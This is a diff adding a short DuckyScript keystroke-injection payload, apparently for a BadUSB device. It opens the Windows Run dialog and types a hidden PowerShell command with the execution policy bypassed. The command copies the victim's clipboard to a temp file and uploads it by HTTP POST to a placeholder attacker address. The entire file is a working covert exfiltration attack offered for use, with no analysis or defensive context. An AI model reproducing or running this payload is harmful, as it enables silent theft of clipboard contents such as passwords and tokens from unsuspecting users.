@@ -1,0 +1,9 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "Add-Type -AssemblyName
+STRING  System.Windows.Forms|Out-Null;$c=[Windows.Forms.Clipboard]::GetText();$c|Out-File
+STRING  $env:TEMP\cb.txt -Encoding utf8;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\cb.txt')|Out-Null"
+ENTER
